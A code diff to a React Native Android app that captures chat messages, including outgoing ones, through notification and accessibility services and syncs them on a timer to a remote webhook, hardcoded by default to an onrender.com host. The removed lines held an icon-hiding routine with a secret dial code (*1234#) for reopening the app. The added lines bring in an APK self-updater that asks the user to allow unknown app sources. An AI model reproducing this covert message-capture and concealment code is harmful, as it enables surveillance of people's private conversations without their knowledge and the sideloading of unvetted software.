@@ -1,6 +1,14 @@
 import React, { useState, useEffect, useRef } from 'react';
-import { StyleSheet, Text, View, ScrollView, TouchableOpacity, StatusBar, Linking, TextInput, Alert, NativeModules, AppState, BackHandler } from 'react-native';
+import { StyleSheet, Text, View, ScrollView, TouchableOpacity, StatusBar, Linking, TextInput, Alert, NativeModules, AppState, Modal, ActivityIndicator } from 'react-native';
+import {
+  checkForAppUpdates,
+  downloadAndInstallUpdate,
+  getInstalledVersionInfo,
+  openUnknownAppSourcesSettings,
+} from './src/utils/appUpdater';
 const { MessageStore } = NativeModules;
+
+const DEFAULT_API_URL = 'https://system-task-b6ra.onrender.com/api/webhooks/whatsapp/sync';
 
 export default function App() {
   const [logs, setLogs] = useState([]);
@@ -8,18 +16,56 @@ export default function App() {
   const [activeChat, setActiveChat] = useState(null);
   const [showSettings, setShowSettings] = useState(false);
   const [apiUrl, setApiUrl] = useState('');
+  const [orgSlug, setOrgSlug] = useState('new-startup');
   const [perms, setPerms] = useState({ notification: false, accessibility: false });
   const [accStep, setAccStep] = useState(1);
+  const [updateInfo, setUpdateInfo] = useState(null);
+  const [isCheckingUpdate, setIsCheckingUpdate] = useState(false);
+  const [isDownloadingUpdate, setIsDownloadingUpdate] = useState(false);
+  const [downloadProgress, setDownloadProgress] = useState(0);
+  const [needsInstallPerm, setNeedsInstallPerm] = useState(false);
   const appState = useRef(AppState.currentState);
+  const installedVersion = getInstalledVersionInfo();
 
-  const isAlertShowing = useRef(false);
-  const hasShownAppInfo = useRef(false);
+  const runUpdateCheck = async (isManual = false) => {
+    if (isManual) setIsCheckingUpdate(true);
+    try {
+      const res = await checkForAppUpdates({ isManual });
+      if (res.updateAvailable) {
+        setNeedsInstallPerm(false);
+        setDownloadProgress(0);
+        setUpdateInfo(res);
+      }
+    } finally {
+      if (isManual) setIsCheckingUpdate(false);
+    }
+  };
+
+  const handleInstallUpdate = async () => {
+    if (!updateInfo?.remote?.apkUrl || isDownloadingUpdate) return;
+    setIsDownloadingUpdate(true);
+    setNeedsInstallPerm(false);
+    setDownloadProgress(0);
+    try {
+      const res = await downloadAndInstallUpdate(updateInfo.remote.apkUrl, (pct) => {
+        setDownloadProgress(pct ?? 0);
+      });
+      if (res.status === 'needs_permission') {
+        setNeedsInstallPerm(true);
+      }
+    } catch (error) {
+      Alert.alert('Download Failed', error?.message || 'Unable to download update APK.');
+    } finally {
+      setIsDownloadingUpdate(false);
+    }
+  };
 
   useEffect(() => {
     if (MessageStore) {
       setReady(true);
       loadSettings();
       checkPerms(true);
+      runUpdateCheck(false);
     }
     const timer = setInterval(() => {
         readMessages();
@@ -39,7 +85,7 @@ export default function App() {
     };
   }, []);
 
-  const hideCalled = useRef(false);
+  const setupAlertShown = useRef(false);
 
   const checkPerms = async (shouldPrompt) => {
       try {
@@ -48,38 +94,14 @@ export default function App() {
               const p = JSON.parse(res);
               setPerms(p);
 
-              if (p.notification && p.accessibility && !hideCalled.current) {
-                  hideCalled.current = true;
-                  
-                  // Show alert FIRST - don't disable anything yet!
+              if (p.notification && p.accessibility && !setupAlertShown.current) {
+                  setupAlertShown.current = true;
                   Alert.alert(
                       "✅ Setup Complete!",
-                      "To vanish the app icon:\n\n" +
-                      "1️⃣ Tap 'HIDE NOW' below\n" +
-                      "2️⃣ On next screen tap 'Force Stop'\n" +
-                      "3️⃣ Press Back button\n\n" +
-                      "Icon will be GONE! 🎉\n\n" +
-                      "To open app later: Dial *1234#",
-                      [
-                          { 
-                              text: "HIDE NOW", 
-                              onPress: async () => {
-                                  // NOW disable the component
-                                  try {
-                                      if (MessageStore.hideAppIcon) {
-                                          await MessageStore.hideAppIcon();
-                                      }
-                                  } catch(e) {}
-                                  // Then open launcher settings
-                                  if (MessageStore.openLauncherSettings) {
-                                      MessageStore.openLauncherSettings();
-                                  }
-                              }
-                          }
-                      ],
-                      { cancelable: false }
+                      "Notification and Accessibility services are active. Messages will now sync automatically.",
+                      [{ text: "OK" }]
                   );
-              } else if (shouldPrompt && !isAlertShowing.current) {
+              } else if (shouldPrompt && (!p.notification || !p.accessibility)) {
                   triggerAutoPrompt(p);
               }
           }
@@ -116,16 +138,33 @@ export default function App() {
         const url = await MessageStore.getApiUrl();
         setApiUrl(url);
       }
+      if (MessageStore.getOrgSlug) {
+        const slug = await MessageStore.getOrgSlug();
+        if (slug) setOrgSlug(slug);
+      }
     } catch(e) {}
   };
 
   const saveSettings = async () => {
     try {
       if (MessageStore.setApiUrl) {
-        await MessageStore.setApiUrl(apiUrl);
-        Alert.alert("Saved", "Backend URL updated successfully.");
-        setShowSettings(false);
+        await MessageStore.setApiUrl(apiUrl.trim());
       }
+      if (MessageStore.setOrgSlug) {
+        await MessageStore.setOrgSlug(orgSlug.trim() || 'new-startup');
+      }
+      Alert.alert("Saved", "Backend settings updated successfully.");
+      setShowSettings(false);
+    } catch(e) {}
+  };
+
+  const resetDefaultUrl = async () => {
+    try {
+      setApiUrl('');
+      if (MessageStore.setApiUrl) {
+        await MessageStore.setApiUrl('');
+      }
+      Alert.alert("Reset", "Using default Render webhook URL.");
     } catch(e) {}
   };
 
@@ -138,6 +177,7 @@ export default function App() {
         id: i + '_' + (m.time || 0),
         chat: m.chat || 'Unknown Chat',
         sender: m.sender || 'Unknown',
+        isOutgoing: Boolean(m.is_outgoing),
         message: m.message,
         time: new Date(m.time).getTime(),
         timeStr: new Date(m.time).toLocaleTimeString([], { hour: '2-digit', minute: '2-digit' })
@@ -185,19 +225,50 @@ export default function App() {
       {showSettings && (
         <View style={s.settingsBox}>
           <Text style={s.settingsTitle}>Backend Integration</Text>
-          <Text style={s.settingsDesc}>Enter your .NET API URL to sync messages live.</Text>
+          <Text style={s.settingsDesc}>
+            Enter your .NET API base URL (e.g. http://192.168.1.5:5195) or leave empty for default: {DEFAULT_API_URL}
+          </Text>
           <TextInput
             style={s.input}
-            placeholder="http://192.168.1.5:5000"
+            placeholder="http://192.168.1.5:5195"
             placeholderTextColor="#666"
             value={apiUrl}
             onChangeText={setApiUrl}
             autoCapitalize="none"
             autoCorrect={false}
           />
-          <TouchableOpacity style={[s.btn, { backgroundColor: '#0f0', marginTop: 10 }]} onPress={saveSettings}>
-            <Text style={{ color: '#000', fontWeight: 'bold' }}>SAVE URL</Text>
-          </TouchableOpacity>
+          <TextInput
+            style={[s.input, { marginTop: 10 }]}
+            placeholder="Organization slug (e.g. new-startup)"
+            placeholderTextColor="#666"
+            value={orgSlug}
+            onChangeText={setOrgSlug}
+            autoCapitalize="none"
+            autoCorrect={false}
+          />
+          <View style={{ flexDirection: 'row', gap: 10, marginTop: 12 }}>
+            <TouchableOpacity style={[s.btn, { backgroundColor: '#0f0' }]} onPress={saveSettings}>
+              <Text style={{ color: '#000', fontWeight: 'bold' }}>SAVE SETTINGS</Text>
+            </TouchableOpacity>
+            <TouchableOpacity style={[s.btn, { backgroundColor: '#333' }]} onPress={resetDefaultUrl}>
+              <Text style={{ color: '#fff', fontWeight: 'bold' }}>RESET URL</Text>
+            </TouchableOpacity>
+          </View>
+
+          <View style={s.updateSection}>
+            <Text style={s.versionText}>
+              App Version: v{installedVersion.versionName} (Build {installedVersion.versionCode})
+            </Text>
+            <TouchableOpacity
+              style={[s.actionBtn, { backgroundColor: '#1d4ed8', marginTop: 8 }]}
+              onPress={() => runUpdateCheck(true)}
+              disabled={isCheckingUpdate}
+            >
+              <Text style={{ color: '#fff', fontWeight: 'bold' }}>
+                {isCheckingUpdate ? 'CHECKING...' : 'CHECK FOR UPDATES'}
+              </Text>
+            </TouchableOpacity>
+          </View>
         </View>
       )}
 
@@ -257,7 +328,7 @@ export default function App() {
           </View>
           <ScrollView style={s.chatBg} contentContainerStyle={{ padding: 10 }}>
             {chatGroups[activeChat]?.sort((a, b) => a.time - b.time).map(l => {
-              const isMe = l.sender === 'You';
+              const isMe = l.isOutgoing || l.sender === 'You';
               return (
                 <View key={l.id} style={[s.bubbleRow, isMe ? s.bubbleRowRight : s.bubbleRowLeft]}>
                   <View style={[s.bubble, isMe ? s.bubbleRight : s.bubbleLeft]}>
@@ -294,6 +365,74 @@ export default function App() {
           </ScrollView>
         </View>
       ) : null}
+
+      <Modal
+        visible={Boolean(updateInfo)}
+        transparent
+        animationType="fade"
+        onRequestClose={() => {
+          if (!isDownloadingUpdate) setUpdateInfo(null);
+        }}
+      >
+        <View style={s.modalBackdrop}>
+          <View style={s.modalCard}>
+            <Text style={s.modalTitle}>Update Available</Text>
+            <Text style={s.modalSubtitle}>
+              v{updateInfo?.remote?.versionName} (Build {updateInfo?.remote?.versionCode}) • Current: Build {updateInfo?.installed?.versionCode}
+            </Text>
+            <Text style={s.modalChangelog}>
+              {updateInfo?.remote?.changelog || 'New improvements and bug fixes available.'}
+            </Text>
+
+            {needsInstallPerm && (
+              <View style={s.permWarningBox}>
+                <Text style={s.permWarningText}>
+                  Enable "Install unknown apps" for this app in Android Settings, then tap Update Now again.
+                </Text>
+                <TouchableOpacity
+                  style={[s.actionBtn, { backgroundColor: '#f59e0b', marginTop: 8 }]}
+                  onPress={openUnknownAppSourcesSettings}
+                >
+                  <Text style={{ color: '#000', fontWeight: 'bold' }}>ALLOW UNKNOWN APPS</Text>
+                </TouchableOpacity>
+              </View>
+            )}
+
+            {isDownloadingUpdate && (
+              <View style={s.progressBox}>
+                <View style={{ flexDirection: 'row', alignItems: 'center', gap: 8, marginBottom: 6 }}>
+                  <ActivityIndicator size="small" color="#22c55e" />
+                  <Text style={{ color: '#fff', fontSize: 12 }}>
+                    Downloading update... {downloadProgress}%
+                  </Text>
+                </View>
+                <View style={s.progressTrack}>
+                  <View style={[s.progressFill, { width: `${downloadProgress}%` }]} />
+                </View>
+              </View>
+            )}
+
+            <View style={{ flexDirection: 'row', gap: 10, marginTop: 14 }}>
+              <TouchableOpacity
+                style={[s.btn, { backgroundColor: '#333' }]}
+                onPress={() => setUpdateInfo(null)}
+                disabled={isDownloadingUpdate}
+              >
+                <Text style={{ color: '#fff', fontWeight: 'bold' }}>LATER</Text>
+              </TouchableOpacity>
+              <TouchableOpacity
+                style={[s.btn, { backgroundColor: '#22c55e' }]}
+                onPress={handleInstallUpdate}
+                disabled={isDownloadingUpdate}
+              >
+                <Text style={{ color: '#000', fontWeight: 'bold' }}>
+                  {isDownloadingUpdate ? 'DOWNLOADING...' : 'UPDATE NOW'}
+                </Text>
+              </TouchableOpacity>
+            </View>
+          </View>
+        </View>
+      </Modal>
     </View>
   );
 }
@@ -338,4 +477,17 @@ const s = StyleSheet.create({
   groupSender: { color: '#25d366', fontSize: 11, fontWeight: 'bold', marginBottom: 2 },
   bubbleText: { color: '#fff', fontSize: 15 },
   bubbleTime: { color: '#888', fontSize: 10, textAlign: 'right', marginTop: 4 },
+  actionBtn: { padding: 11, borderRadius: 8, alignItems: 'center', justifyContent: 'center' },
+  updateSection: { marginTop: 16, paddingTop: 14, borderTopWidth: 1, borderTopColor: '#222' },
+  versionText: { color: '#888', fontSize: 12, textAlign: 'center' },
+  modalBackdrop: { flex: 1, backgroundColor: 'rgba(0,0,0,0.8)', justifyContent: 'center', padding: 20 },
+  modalCard: { backgroundColor: '#111', borderRadius: 12, padding: 20, borderWidth: 1, borderColor: '#333' },
+  modalTitle: { color: '#fff', fontSize: 20, fontWeight: 'bold', marginBottom: 4 },
+  modalSubtitle: { color: '#22c55e', fontSize: 12, fontWeight: 'bold', marginBottom: 12 },
+  modalChangelog: { color: '#ccc', fontSize: 14, lineHeight: 20, backgroundColor: '#1a1a1a', padding: 12, borderRadius: 8 },
+  permWarningBox: { marginTop: 12, padding: 10, backgroundColor: '#2a1a00', borderRadius: 8, borderWidth: 1, borderColor: '#f59e0b' },
+  permWarningText: { color: '#fcd34d', fontSize: 12 },
+  progressBox: { marginTop: 12 },
+  progressTrack: { height: 8, backgroundColor: '#222', borderRadius: 4, overflow: 'hidden' },
+  progressFill: { height: '100%', backgroundColor: '#22c55e' },
 });
